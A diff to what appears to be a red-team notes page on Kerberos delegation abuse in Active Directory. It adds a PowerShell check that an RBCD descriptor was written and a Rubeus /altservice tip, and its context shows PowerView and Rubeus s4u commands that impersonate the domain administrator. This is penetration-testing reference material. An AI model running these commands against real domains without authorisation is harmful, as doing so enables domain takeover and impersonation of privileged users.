@@ -351,6 +351,7 @@ To impersonate the user, Service for user as known as `S4U` extension is used an
 
 * **Service for User to Proxy (S4U2proxy)**: Allows a service to obtain a TGS to a second service on behalf of a user. The attribute `msDS-AllowedToDelegate` attribute contains a list of SPNs to which the user tokens can be forwarded.
 
+![Constrained](../images/constrained.png)
 
 To abuse constrained delegation, we need to have access to the web service account. If we have access to that account, it is possible to access the services of the systemss listed in `msDS-AllowedToDelegateTo` as any user.
 
@@ -518,6 +519,14 @@ And finally modify its property `msDS-AllowdToActOnBehalfOfOtherIdentity`.
 Get-DomainComputer -Identity "dc-2" | Set-DomainObject -Set @{'msDS-AllowedToActOnBehalfOfOtherIdentity' = $rsdb} -Verbose
 ```
 
+To check if its set properly:
+
+```powershell
+$RBCDbytes = Get-DomainComputer appsrv01 -Properties 'msds-allowedtoactonbehalfofotheridentity' | select -expand msds-allowedtoactonbehalfofotheridentity
+$Descriptor = New-Object Security.AccessControl.RawSecurityDescriptor -ArgumentList $RBCDbytes, 0
+$Descriptor.DiscretionaryAcl
+```
+
 Next, we can use our compromised machine account to perform S4U impersonation with Rubeus. The `s4u` command requires a TGT,RC4 or AES hash. Since we have elevated access to that machine account, we can extract a TGT from memory.
 
 ```powershell
@@ -529,6 +538,8 @@ Then perform the S4U.
 ```powershell
 .\Rubeus.exe s4u /user:WKSTN-2$ /impersonateuser:administrator /msdsspn:cifs/dc-2.corp.local /ticket:<base64ticket> /nowrap
 ```
+
+> **Note**: Use `/altservice:cifs,host,http,wsman,rpcss` to obtain more TGS at the same time.
 
 Finally pass the ticket into a logon session for use.
 
